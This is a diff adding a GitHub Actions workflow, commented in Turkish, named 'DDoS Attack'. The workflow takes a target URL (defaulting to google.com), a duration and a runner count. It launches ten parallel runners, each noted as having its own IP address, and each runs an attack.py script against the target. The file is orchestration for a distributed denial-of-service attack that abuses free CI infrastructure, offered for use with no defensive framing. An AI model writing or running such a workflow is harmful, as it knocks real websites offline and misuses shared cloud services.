@@ -1,0 +1,50 @@
+name: DDoS Attack
+
+on:
+  # Manuel tetikleme (Workflow -> Run workflow)
+  workflow_dispatch:
+    inputs:
+      target_url:
+        description: 'Hedef URL'
+        required: true
+        default: 'https://www.google.com'
+      duration:
+        description: 'Saldırı süresi (saniye)'
+        required: true
+        default: '60'
+      num_jobs:
+        description: 'Kaç adet runner (sunucu) kullanılacak?'
+        required: true
+        default: '10' # Bu sayıyı artırarak daha fazla IP adresi kullanabilirsiniz
+
+jobs:
+  ddos:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        # Buradaki 'num_jobs' değeri, kaç adet bağımsız runner (sunucu) oluşturulacağını belirler.
+        # Her runner, kendi IP adresine sahiptir.
+        job_id: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10] 
+      max-parallel: 10 # Aynı anda en fazla 10 runner çalışsın
+    steps:
+      - name: Checkout code
+        uses: actions/checkout@v3
+
+      - name: Set up Python
+        uses: actions/setup-python@v4
+        with:
+          python-version: '3.x'
+
+      - name: Install dependencies
+        run: |
+          pip install requests
+
+      - name: Run DDoS Attack
+        env:
+          TARGET_URL: ${{ github.event.inputs.target_url }}
+          DURATION: ${{ github.event.inputs.duration }}
+        run: |
+          echo "Runner ID: ${{ matrix.job_id }}"
+          echo "Hedef: $TARGET_URL"
+          echo "Süre: $DURATION saniye"
+          python attack.py $DURATION
